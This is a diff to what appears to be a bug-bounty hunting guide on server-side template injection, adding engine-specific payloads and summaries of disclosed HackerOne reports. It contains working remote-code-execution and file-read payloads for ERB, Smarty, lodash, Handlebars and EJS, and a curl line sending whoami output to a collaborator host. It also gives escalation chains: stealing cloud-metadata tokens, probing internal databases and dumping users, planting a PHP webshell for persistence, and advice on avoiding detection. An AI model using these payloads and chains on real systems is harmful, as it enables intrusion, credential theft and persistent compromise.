@@ -325,6 +325,17 @@ $rt.getRuntime().exec("id")
 <%= `curl http://COLLABORATOR/#{whoami}` %>
 ```
 
+**Rails `render inline:` sink** (raw request param compiled as ERB, GET-reachable):
+```ruby
+# GET /echo?content_type=test&content=<%25%20%60touch%20me%60%20%25%3E
+render inline: params[:content]   # controller line
+# content param payloads (URL-encode the ERB tags):
+<% `touch me` %>
+<%= system("id") %>
+<%= File.read('/etc/passwd') %>
+# the content_type param is attacker-controlled too
+```
+
 ### Mako (Python)
 
 **Detection:**
@@ -372,6 +383,37 @@ ${T(org.springframework.util.StreamUtils).copyToByteArray(T(java.lang.Runtime).g
 {literal}<script>alert(1)</script>{/literal}
 ```
 
+**File read (raw PHP via `{php}` block):**
+```php
+{php}$s = file_get_contents('/etc/passwd', NULL, NULL, 0, 100); var_dump($s);{/php}
+```
+
+### JavaScript / Node.js (Handlebars, Nunjucks, lodash `_.template`, EJS)
+
+**Detection — Node engines often do NOT evaluate math; use prototype probes:**
+```
+{{this}}                      → [Object Object] = Node/Handlebars-family backend
+{{this.__proto__}}            → [Object Object]
+{{this.__proto__.constructor.name}} → Object
+${7*7}                        → 49 if lodash/EJS-style interpolation is live
+```
+
+**lodash `_.template` RCE** (user input concatenated into a template source string executes interpolations):
+```javascript
+${JSON.stringify(process.env)}
+<%= global.process.mainModule.require('child_process').execSync('id').toString() %>
+```
+
+**Handlebars RCE:**
+```javascript
+{{this.constructor.constructor('return process')().mainModule.require('child_process').execSync('id').toString()}}
+```
+
+**EJS RCE:**
+```javascript
+<%= global.process.mainModule.require('child_process').execSync('id').toString() %>
+```
+
 ---
 
 ## Common Root Causes
@@ -389,6 +431,10 @@ ${T(org.springframework.util.StreamUtils).copyToByteArray(T(java.lang.Runtime).g
 6. **Search results with highlighted terms** — Search features that highlight the search term in results using a template: `{{ results }}`. If the search term itself contains template syntax, it evaluates.
 
 7. **Markdown/wiki renderers with custom extensions** — Some markdown engines allow custom template tags. If the markdown renderer passes content through a template engine after markdown-to-HTML conversion, SSTI is present.
+
+8. **Async email renderers (welcome/transactional/invite flows)** — Templates compiled into emails during signup, password reset, invite-a-friend, or promo campaigns. Reflection NEVER appears in the HTTP response — the eval result shows up in the email subject/body (often asynchronously). Signup/profile fields (First Name, last name, nickname) are user-controlled template inputs. This is how a math probe like `{{7*7}}` in a Name field fires in an email subject, not on-page.
+
+9. **Template-function / library sinks** — User input passed into a template-compiling API rather than a variable binding: `_.template("Hello " + input)` (lodash), Rails `render inline: params[:content]` (ActionView), `ejs.render(input)`, Handlebars/Nunjucks compile. The input is treated as template SOURCE and executes engine expressions directly.
 
 ---
 
@@ -475,57 +521,29 @@ A B2B SaaS platform generates PDF invoices using JasperReports with Freemarker t
 
 ---
 
-## Chains & Compositions (Senior Hunting)
+## Disclosed Report Citations
 
-SSTI as standalone math-eval is Medium. The payout multiplier comes from escalating to RCE and chaining that RCE into access, exfil, or lateral movement.
+Distilled from 6 publicly-disclosed HackerOne SSTI reports (5 exploitable findings + 1 non-finding that sharpens the false-positive gate). Citation format: `H1 #ID` — payload → what it proves.
 
-### Chain 1 — SSTI + Cloud Metadata → Cloud Account Compromise
+### Email-renderer sinks (signup / invite / welcome flows)
 
-- **A.** Confirm SSTI on any engine that can execute HTTP requests (Jinja2 `popen`, Freemarker/Runtime.exec, Twig `include`).
-- **B.** Query cloud metadata endpoint from the compromised server:
-  - AWS: `http://169.254.169.254/latest/meta-data/iam/security-credentials/`
-  - GCP: `http://metadata.google.internal/computeMetadata/v1/project/service-accounts/default/token`
-  - Azure: `http://169.254.169.254/metadata/identity/oauth2/token`
-- **C.** Exfil the returned IAM/token credentials to attacker server.
-- **Impact:** Cloud account compromise — the IAM token often grants admin-level access to the cloud environment.
-- **Real shape:** Multiple AWS IAM key exfiltration cases via SSTI 2019-2023. Cross-refs `hunt-ssrf-cloud`, `hunt-ssrf`.
+- **#1104349** — Glovo. `{{7*7}}` in the signup **First Name** field; the computed result appears as `49, welcome to Glovo!` in the **welcome email subject**, not in any HTTP response. Proves the async-email sink: template eval fires in the transactional mail renderer, so reflection shows up in email, never on-page. Math-eval confirmed; report stops short of RCE. → Root Cause 8.
 
-### Chain 2 — SSTI + Internal Network → Lateral Movement to Database
+- **#164224** — Smarty on a site profile: **firstname / lastname / nickname** fields flow into an invite-a-friend email. Fingerprint `{$smarty.version}`, then `{php}...{/php}` blocks execute raw PHP — `{php}file_get_contents('/etc/passwd'){/php}` returns the file (file read) with `{system('id')}`-style RCE available in the same block. → Smarty section + Root Cause 4/8.
 
-- **A.** Confirm RCE via SSTI.
-- **B.** Use the compromised host to probe internal IP ranges: `curl http://10.0.0.1:3306`, `curl http://10.0.0.2:3306`, etc.
-- **C.** If a MySQL/PostgreSQL endpoint is found, connect using runtime-available database client: `mysql -h 10.0.0.5 -u root -e "SELECT * FROM users"`.
-- **D.** Exfil user credentials / PII.
-- **Impact:** From a single SSTI to full database extraction without authenticating to the database directly.
-- **Real shape:** Enterprise pentest chains 2020-2023. Cross-refs `hunt-rce`.
+### JavaScript / Node.js template engines
 
-### Chain 3 — SSTI + File Read → Secret/Key Exfil → Privilege Escalation
+- **#423541** — Return Magic (Shopify app). Email-template editor on a Node backend: `{{this}}` → `[Object Object]`, `{{this.__proto__}}` → `[Object Object]`, `{{this.__proto__.constructor.name}}` → `Object`. Node/Handlebars-family engines answer prototype probes where Jinja2/Twig don't. Report stops at fingerprint — the signal itself is the takeaway. → JavaScript/Node detection section.
 
-- **A.** Confirm SSTI with file read capability.
-- **B.** Read `/etc/passwd`, `.env`, `config.py`, `wp-config.php`, `database.yml`, or whatever configuration files the stack uses.
-- **C.** Extract database credentials, API keys, JWT signing secrets, or admin session tokens from these files.
-- **D.** Use the extracted secrets to authenticate as admin or compromise another service.
-- **Impact:** From SSTI to admin access on the platform. The config file often contains credentials that unlock a much wider attack surface.
-- **Real shape:** Multiple disclosed config-file-read-to-admin cases. Cross-refs `hunt-source-leak`.
+- **#904672** — lodash `_.template` in an Express app: user input is concatenated into the template source, so `${JSON.stringify(process.env)}` dumps the environment (RCE). Proves the template-function/library sink and the lodash `${...}` / `<%= %>` dialect. → JavaScript/Node section + Root Cause 9.
 
-### Chain 4 — SSTI + RCE → Persistent Backdoor
+### ERB / Rails
 
-- **A.** Confirm RCE via SSTI.
-- **B.** Write a webshell or cron job to maintain access after the template cache clears: `echo '<?php system($_GET["c"]); ?>' > /var/www/html/shell.php`.
-- **C.** Verify persistence by accessing the webshell.
-- **Impact:** Persistent access to the compromised server beyond the template injection session.
-- **Real shape:** Red team persistence operations; bug bounty programs rarely accept this but enterprise pentests reward it.
+- **#942103** — Rails ActionView `render inline: params[:content]` evaluates ERB straight from the request (GET-reachable). Payload `<% `touch me` %>` (URL-encoded) creates a file — RCE. Also notes the `content_type` param is attacker-controlled. → ERB `render inline:` sink + Root Cause 9.
 
-### Operator-level pattern
+### Non-finding (false-positive gate)
 
-When you get `{{7*7}} → 49`, your first escalation attempt should be **file read**, not **RCE**. File read (`/etc/passwd`, config files) is quieter and still pays well if RCE is blocked by sandbox. If file read works, you're in — then use the file contents to look for database credentials or API keys that open a separate RCE path. The SSTI RCE payload is the most detectable thing you can send; try file read first, then OOB, then inline RCE.
-
-Cross-references:
-- `hunt-rce` — Chains 1, 2, 4
-- `hunt-ssrf-cloud` — Chain 1
-- `hunt-source-leak` — Chain 3
-- `security-arsenal` — Engine-specific escape payload tree
-- `triage-validation` — Pre-Severity Gate for sandboxed vs unsandboxed
+- **#3584149** — Invalid: the researcher sent `curl -os{system("sleep 10")} --url oast.fun` and mistook curl's own CLI `{...}` globbing error ("unmatched close brace/bracket") for server-side template evaluation; the 200/10s was curl fetching a Collaborator URL, not SSTI. Teaches: a **shell/CLI parsing artifact is not a template signal** — require server-side reflection in the response or email before logging anything.
 
 ---
 
@@ -548,3 +566,11 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-file-upload`** — Office docs, SVGs, and email templates uploaded by the user are common SSTI surfaces (the server re-renders them). Chain primitive: upload a DOCX whose `word/document.xml` contains `${T(java.lang.Runtime).getRuntime().exec("id")}` to a Velocity/Freemarker-driven mail-merge → RCE.
 - **`security-arsenal`** — Reach for the engine-specific escape payload tree: Jinja2 class-walker variants (`__subclasses__()[N]` index hunting), Twig `_self.env` registerUndefinedFilterCallback, Freemarker `?new()` Execute, ERB backticks, Velocity `$class.inspect`, Smarty `{php}...{/php}`, plus the WAF-bypass variants (`{{request|attr('application')|...}}`, Unicode escapes, `{%print(...)%}`).
 - **`triage-validation`** — Apply the Pre-Severity Gate before claiming Critical RCE. A `{{7*7}} → 49` reflection inside a sandboxed engine (e.g., Twig sandbox mode, Jinja2 SandboxedEnvironment with no escape) is Medium SSTI, not Critical RCE. Prove `id`/OOB DNS callback with a unique marker before writing the report.
+
+**Chain primitives (operational order):**
+
+1. **SSTI + Cloud Metadata → cloud account compromise** — Confirm RCE, then hit `http://169.254.169.254/latest/meta-data/iam/security-credentials/` (AWS), `http://metadata.google.internal/computeMetadata/v1/...` (GCP), `http://169.254.169.254/metadata/identity/oauth2/token` (Azure) and exfil the token. Cross-ref `hunt-ssrf-cloud`.
+2. **SSTI + Internal Network → DB lateral movement** — From RCE, probe `10.0.0.0/8` for `3306`/`5432`, then connect with the runtime's mysql client and dump `users`. Cross-ref `hunt-rce`.
+3. **SSTI + File Read → secret exfil → privilege escalation** — Read `.env`, `config.py`, `wp-config.php`, `database.yml`; extract DB creds / JWT signing secrets / admin tokens. Cross-ref `hunt-source-leak`.
+4. **SSTI + RCE → persistent backdoor** — `echo '<?php system($_GET["c"]); ?>' > /var/www/html/shell.php` or a cron job after the template cache clears. Enterprise-only.
+5. **Operator rule:** after `{{7*7}} → 49`, escalate to **file read first**, then OOB DNS, then inline RCE — the RCE payload is the most detectable thing you can send. File read is quieter and still pays if the sandbox blocks exec.
